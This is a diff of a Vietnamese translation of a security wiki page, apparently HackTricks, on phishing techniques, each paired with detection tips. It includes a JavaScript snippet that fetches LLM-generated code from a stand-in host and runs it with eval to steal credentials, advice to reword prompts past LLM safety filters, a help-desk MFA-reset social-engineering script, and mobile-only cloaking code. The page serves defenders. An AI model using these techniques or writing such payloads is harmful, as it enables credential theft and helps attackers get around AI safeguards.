+• Thêm **biểu ngữ động** làm nổi bật các thư được gửi từ hệ thống tự động không đáng tin cậy (dựa trên bất thường ARC/DKIM).  
+• Triển khai **cụm từ xác minh sinh trắc học giọng nói** cho các yêu cầu qua điện thoại có rủi ro cao.  
+• Liên tục mô phỏng các mồi nhử do AI tạo ra trong chương trình nâng cao nhận thức – các mẫu tĩnh đã lỗi thời.
 
-Xem thêm – lạm dụng agentic browsing để phishing thông tin đăng nhập:
+Xem thêm – lạm dụng trình duyệt tự hành để lừa đảo đánh cắp thông tin đăng nhập:
 
 {{#ref}}
 ai-agent-mode-phishing-abusing-hosted-agent-browsers.md
 {{#endref}}
 
-Xem thêm – lạm dụng các công cụ CLI cục bộ và MCP của AI agent (để kiểm kê secret và phát hiện):
+Xem thêm – lạm dụng công cụ CLI cục bộ và MCP của tác nhân AI (để kiểm kê bí mật và phát hiện):
 
 {{#ref}}
 ai-agent-abuse-local-ai-cli-tools-and-mcp.md
 {{#endref}}
 
-## Lắp ráp JavaScript phishing lúc chạy với sự hỗ trợ của LLM (tạo mã trong browser)
+## <span class="translation-source-anchor" id="llm-assisted-runtime-assembly-of-phishing-javascript-in-browser-codegen"></span>Lắp ghép JavaScript lừa đảo trong lúc chạy với sự hỗ trợ của LLM (tạo mã ngay trong trình duyệt)
 
-Attackers có thể phát tán HTML trông có vẻ lành tính và **tạo stealer lúc chạy** bằng cách yêu cầu **API LLM đáng tin cậy** viết JavaScript, sau đó thực thi ngay trong browser (ví dụ: `eval` hoặc `<script>` động).<sup>[[8]](#references)</sup>
+Kẻ tấn công có thể phát tán HTML trông vô hại và **tạo mã đánh cắp dữ liệu ngay khi chạy** bằng cách yêu cầu một **API LLM đáng tin cậy** viết JavaScript, rồi thực thi mã đó trong trình duyệt (ví dụ: `eval` hoặc `<script>` động).<sup>[[8]](#references)</sup>
 
-1. **Prompt-as-obfuscation:** mã hóa URL exfil/Base64 trong prompt; lặp lại cách diễn đạt để vượt qua bộ lọc an toàn và giảm hiện tượng hallucination.
-2. **Lời gọi API phía client:** khi tải trang, JS gọi đến một LLM công khai (Gemini/DeepSeek/etc.) hoặc CDN proxy; chỉ có prompt/lời gọi API xuất hiện trong HTML tĩnh.
-3. **Lắp ráp và thực thi:** nối phản hồi lại với nhau rồi thực thi (đa hình theo từng lượt truy cập):
+1. **Dùng lời nhắc để che giấu:** mã hóa URL rò rỉ dữ liệu/các chuỗi Base64 trong lời nhắc; lặp lại và điều chỉnh câu chữ để vượt qua bộ lọc an toàn và giảm hiện tượng bịa đặt.
+2. **Gọi API phía máy khách:** khi tải trang, JS gọi một LLM công khai (Gemini/DeepSeek, v.v.) hoặc proxy CDN; trong HTML tĩnh chỉ có lời nhắc/lệnh gọi API.
+3. **Lắp ghép và thực thi:** nối phản hồi rồi thực thi nó (đa hình theo từng lượt truy cập):
 
 ```javascript
 fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages:[{role:"user",content:promptText}]}),headers:{"Content-Type":"application/json",Authorization:`Bearer ${apiKey}`}})
@@ -624,22 +624,22 @@ fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages
   .then(j=>{const payload=j.choices?.[0]?.message?.content; eval(payload);});
 ```
 
-4. **Phish/exfil:** code được tạo ra cá nhân hóa mồi nhử (ví dụ: phân tích token LogoKit) và gửi creds đến endpoint được ẩn trong prompt.
+4. **Lừa đảo/đánh cắp dữ liệu:** mã được tạo ra cá nhân hóa mồi nhử (ví dụ: phân tích cú pháp token LogoKit) và gửi thông tin đăng nhập đến điểm cuối được ẩn trong prompt.
 
 **Đặc điểm né tránh**
-- Traffic đi qua các domain LLM phổ biến hoặc proxy CDN uy tín; đôi khi dùng WebSocket để kết nối đến backend.
-- Không có payload tĩnh; JS độc hại chỉ tồn tại sau khi render.
-- Các lần tạo không xác định trước tạo ra stealer **duy nhất** cho mỗi session.
+- Lưu lượng truy cập đi đến các miền LLM nổi tiếng hoặc proxy CDN uy tín; đôi khi thông qua WebSocket đến một máy chủ phụ trợ.
+- Không có tải trọng tĩnh; JavaScript độc hại chỉ tồn tại sau khi kết xuất.
+- Các lần tạo không xác định tạo ra trình đánh cắp dữ liệu **độc nhất** cho mỗi phiên.
 
 **Ý tưởng phát hiện**
-- Chạy sandbox có bật JS; đánh dấu `eval` lúc runtime/tạo script động có nguồn từ phản hồi LLM.
-- Tìm các POST từ front-end đến API LLM ngay sau đó là `eval`/`Function` trên văn bản trả về.
-- Cảnh báo khi có domain LLM không được phê duyệt trong traffic phía client, tiếp theo là các POST chứa thông tin đăng nhập.
+- Chạy môi trường sandbox có bật JavaScript; gắn cờ **`eval` khi chạy/thao tác tạo script động bắt nguồn từ phản hồi LLM**.
+- Tìm các yêu cầu POST từ giao diện người dùng đến API LLM ngay sau đó là `eval`/`Function` trên văn bản trả về.
+- Cảnh báo khi phát hiện miền LLM chưa được phê duyệt trong lưu lượng máy khách, cùng với các yêu cầu POST thông tin xác thực tiếp theo.
 
 ---
 
-## MFA Fatigue / Push Bombing Variant – Forced Reset
-Ngoài kiểu push-bombing cổ điển, operator chỉ cần **buộc đăng ký MFA mới** trong cuộc gọi với bộ phận hỗ trợ, vô hiệu hóa token hiện có của người dùng. Mọi lời nhắc đăng nhập tiếp theo đều có vẻ hợp lệ với nạn nhân.
+## <span class="translation-source-anchor" id="mfa-fatigue--push-bombing-variant--forced-reset"></span>Biến thể làm người dùng kiệt sức vì MFA / dội thông báo đẩy – Buộc đặt lại
+Ngoài kiểu dội thông báo đẩy truyền thống, kẻ tấn công chỉ cần **buộc đăng ký MFA mới** trong cuộc gọi với bộ phận hỗ trợ, vô hiệu hóa token hiện có của người dùng. Mọi yêu cầu đăng nhập tiếp theo đều có vẻ hợp pháp đối với nạn nhân.
 
 ```text
 [Attacker]  →  Help-Desk:  “I lost my phone while travelling, can you unenrol it so I can add a new authenticator?”
@@ -647,40 +647,40 @@ Ngoài kiểu push-bombing cổ điển, operator chỉ cần **buộc đăng k�
 [Attacker]  →  Completes new TOTP enrolment on their own device
 ```
 
-Giám sát các sự kiện AzureAD/AWS/Okta khi **`deleteMFA` + `addMFA`** xảy ra **trong vòng vài phút từ cùng một IP**.
+Theo dõi các sự kiện AzureAD/AWS/Okta trong đó **`deleteMFA` + `addMFA`** xảy ra **trong vòng vài phút từ cùng một IP**.
 
 
 
-## Clipboard Hijacking / Pastejacking
+## <span class="translation-source-anchor" id="clipboard-hijacking--pastejacking"></span>Chiếm quyền clipboard / Pastejacking
 
-Kẻ tấn công có thể âm thầm sao chép các lệnh độc hại vào clipboard của nạn nhân từ một trang web bị xâm nhập hoặc giả mạo tên miền, rồi lừa người dùng dán chúng vào **Win + R**, **Win + X** hoặc cửa sổ terminal, thực thi mã tùy ý mà không cần tải xuống hay đính kèm tệp.
+Kẻ tấn công có thể âm thầm sao chép các lệnh độc hại vào clipboard của nạn nhân từ một trang web bị xâm phạm hoặc giả mạo tên miền, rồi lừa người dùng dán chúng vào **Win + R**, **Win + X** hoặc cửa sổ terminal, thực thi mã tùy ý mà không cần tải xuống hay tệp đính kèm.
 
 
 {{#ref}}
 clipboard-hijacking.md
 {{#endref}}
 
-## Mobile Phishing & Phát tán ứng dụng độc hại (Android & iOS)
+## <span class="translation-source-anchor" id="mobile-phishing--malicious-app-distribution-android--ios"></span>Lừa đảo qua thiết bị di động & phát tán ứng dụng độc hại (Android & iOS)
 
 
 {{#ref}}
 mobile-phishing-malicious-apps.md
 {{#endref}}
 
-### Chiếm quyền liên kết thiết bị WhatsApp bằng QR qua social engineering
-* Một trang dụ nhấp (ví dụ: “kênh” giả mạo của bộ hoặc CERT) hiển thị mã QR WhatsApp Web/Desktop và hướng dẫn nạn nhân quét mã, âm thầm thêm kẻ tấn công làm **thiết bị được liên kết**.<sup>[[12]](#references)</sup>
-* Kẻ tấn công lập tức có thể xem các cuộc trò chuyện và danh bạ cho đến khi phiên bị xóa. Nạn nhân có thể thấy thông báo “thiết bị mới được liên kết” sau đó; đội phòng thủ có thể tìm kiếm các sự kiện liên kết thiết bị bất thường ngay sau khi người dùng truy cập các trang QR không đáng tin cậy.
+### <span class="translation-source-anchor" id="whatsapp-device-linking-hijack-via-qr-social-engineering"></span>Chiếm quyền liên kết thiết bị WhatsApp bằng thủ đoạn lừa đảo xã hội qua mã QR
+* Một trang mồi nhử (ví dụ: “kênh” giả mạo của bộ/ngành hoặc CERT) hiển thị mã QR WhatsApp Web/Desktop và hướng dẫn nạn nhân quét mã, âm thầm thêm kẻ tấn công làm **thiết bị được liên kết**.<sup>[[12]](#references)</sup>
+* Kẻ tấn công ngay lập tức có thể xem cuộc trò chuyện/danh bạ cho đến khi phiên bị gỡ bỏ. Sau đó, nạn nhân có thể thấy thông báo “thiết bị mới được liên kết”; đội phòng thủ có thể tìm các sự kiện liên kết thiết bị bất thường xảy ra ngay sau khi truy cập các trang QR không đáng tin cậy.
 
-### Phishing giới hạn truy cập trên thiết bị di động để né crawler/sandbox
-Các nhóm vận hành ngày càng giới hạn luồng phishing bằng một bước kiểm tra thiết bị đơn giản để crawler trên desktop không bao giờ truy cập được các trang cuối. Một mô hình phổ biến là dùng một script nhỏ kiểm tra DOM có hỗ trợ cảm ứng hay không rồi gửi kết quả đến endpoint của máy chủ; các client không phải thiết bị di động nhận HTTP 500 (hoặc trang trống), trong khi người dùng di động được hiển thị toàn bộ luồng.<sup>[[7]](#references)</sup>
+### <span class="translation-source-anchor" id="mobilegated-phishing-to-evade-crawlerssandboxes"></span>Lừa đảo chỉ nhắm đến thiết bị di động để né trình thu thập dữ liệu/môi trường sandbox
+Kẻ tấn công ngày càng thường giới hạn luồng lừa đảo bằng một bước kiểm tra thiết bị đơn giản để trình thu thập dữ liệu trên máy tính không bao giờ đến được các trang cuối cùng. Một kiểu phổ biến là dùng một tập lệnh nhỏ để kiểm tra DOM có hỗ trợ cảm ứng hay không rồi gửi kết quả đến điểm cuối máy chủ; các máy khách không phải thiết bị di động nhận HTTP 500 (hoặc trang trống), còn người dùng di động được hiển thị toàn bộ quy trình.<sup>[[7]](#references)</sup>
 
-Đoạn client tối giản (logic điển hình):
+Đoạn mã máy khách tối giản (logic điển hình):
 
 ```html
 <script src="/static/detect_device.js"></script>
 ```
 
-`detect_device.js` logic (đơn giản hóa):
+Logic của `detect_device.js` (đơn giản hóa):
 
 ```javascript
 const isMobile = ('ontouchstart' in document.documentElement);
@@ -688,35 +688,35 @@ fetch('/detect', {method:'POST', headers:{'Content-Type':'application/json'}, bo
   .then(()=>location.reload());
 ```
 
-Hành vi máy chủ thường được quan sát:
+Hành vi máy chủ thường được ghi nhận:
 - Thiết lập cookie phiên trong lần tải đầu tiên.
 - Chấp nhận `POST /detect {"is_mobile":true|false}`.
-- Trả về 500 (hoặc nội dung giữ chỗ) cho các yêu cầu GET tiếp theo khi `is_mobile=false`; chỉ phân phát nội dung phishing nếu giá trị là `true`.
+- Trả về 500 (hoặc nội dung giữ chỗ) cho các yêu cầu GET tiếp theo khi `is_mobile=false`; chỉ phân phát nội dung lừa đảo nếu giá trị là `true`.
 
 Heuristic săn tìm và phát hiện:
 - Truy vấn urlscan: `filename:"detect_device.js" AND page.status:500`
-- Telemetry web: chuỗi `GET /static/detect_device.js` → `POST /detect` → HTTP 500 khi thiết bị không phải di động; các đường đi hợp lệ của nạn nhân dùng thiết bị di động trả về 200 cùng HTML/JS tiếp theo.
-- Chặn hoặc xem xét kỹ các trang chỉ hiển thị nội dung dựa trên `ontouchstart` hoặc các kiểm tra thiết bị tương tự.
+- Dữ liệu đo từ xa trên web: chuỗi `GET /static/detect_device.js` → `POST /detect` → HTTP 500 đối với thiết bị không phải di động; các đường dẫn của nạn nhân dùng thiết bị di động hợp lệ trả về 200 kèm HTML/JS tiếp theo.
+- Chặn hoặc kiểm tra kỹ các trang chỉ hiển thị nội dung dựa trên `ontouchstart` hoặc các phép kiểm tra thiết bị tương tự.
 
 Mẹo phòng thủ:
-- Chạy crawler với fingerprint giống thiết bị di động và bật JS để phát hiện nội dung bị ẩn.
-- Cảnh báo về các phản hồi 500 đáng ngờ xảy ra sau `POST /detect` trên các domain mới đăng ký.
+- Chạy trình thu thập dữ liệu với dấu vân tay giống thiết bị di động và bật JS để phát hiện nội dung bị ẩn.
+- Cảnh báo về các phản hồi 500 đáng ngờ xuất hiện sau `POST /detect` trên các tên miền mới đăng ký.
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
-- [1] [Tạo các biến thể domain được sử dụng trong phishing (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
-- [2] [Tìm kiếm phishing: Công cụ và kỹ thuật (0xPatrik)](https://0xpatrik.com/phishing-domains/)
-- [3] [Đánh cắp thông tin xác thực và vượt qua 2FA bằng noVNC (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
+- [1] [Tạo biến thể tên miền được dùng trong các cuộc tấn công lừa đảo (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
+- [2] [Phát hiện lừa đảo: Công cụ và kỹ thuật (0xPatrik)](https://0xpatrik.com/phishing-domains/)
+- [3] [Đánh cắp thông tin đăng nhập và vượt qua 2FA bằng noVNC (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
 - [4] [Đánh cắp phiên và vượt qua 2FA bằng EvilnoVNC (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
 - [5] [Cách cài đặt và cấu hình DKIM với Postfix trên Debian Wheezy (DigitalOcean)](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)
-- [6] [Báo cáo Ứng phó Sự cố Toàn cầu Unit 42 năm 2025 – Phiên bản Social Engineering](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
-- [7] [Silent Smishing – hạ tầng phishing giới hạn cho thiết bị di động và các heuristic (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
-- [8] [Biên giới tiếp theo của các cuộc tấn công lắp ráp lúc chạy: Tận dụng LLM để tạo JavaScript phishing theo thời gian thực](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
-- [9] [Mạo danh, chiếm quyền nhấp chuột và TDS: Bên trong hệ sinh thái phát tán malware](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
-- [10] [Bitsquatting Windows.com (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
-- [11] [Chiếm quyền lưu lượng truy cập đến windows.com của Microsoft bằng cách đảo bit (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
-- [12] [Tình yêu? Thật ư: Ứng dụng hẹn hò giả được dùng làm mồi nhử trong chiến dịch spyware có chủ đích tại Pakistan](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
-- [13] [IoC và mẫu của ESET GhostChat](https://github.com/eset/malware-ioc/tree/master/ghostchat)
-- [14] [Vạch trần AdFection: Discover-Tech biến quảng cáo có mục tiêu thành đường dây phát tán spyware đánh thuê zero-click như thế nào](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
+- [6] [Báo cáo ứng phó sự cố toàn cầu Unit 42 năm 2025 – Phiên bản kỹ nghệ xã hội](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
+- [7] [Smishing âm thầm – cơ sở hạ tầng lừa đảo chỉ nhắm đến thiết bị di động và heuristic phát hiện (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
+- [8] [Biên giới tiếp theo của các cuộc tấn công lắp ráp trong thời gian chạy: Tận dụng LLM để tạo JavaScript lừa đảo theo thời gian thực](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
+- [9] [Mạo danh, chiếm quyền nhấp chuột và TDS: Bên trong hệ sinh thái phát tán phần mềm độc hại](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
+- [10] [Chiếm dụng bit Windows.com (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
+- [11] [Chiếm quyền lưu lượng truy cập đến windows.com của Microsoft bằng cách lật bit (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
+- [12] [Tình yêu? Thật ra là: Ứng dụng hẹn hò giả được dùng làm mồi nhử trong chiến dịch phần mềm gián điệp có chủ đích tại Pakistan](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
+- [13] [IoC và mẫu GhostChat của ESET](https://github.com/eset/malware-ioc/tree/master/ghostchat)
+- [14] [Vạch trần AdFection: Cách Discover-Tech biến quảng cáo nhắm mục tiêu thành đường dây phát tán phần mềm gián điệp đánh thuê không cần nhấp chuột](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
 
 {{#include ../../banners/hacktricks-training.md}}
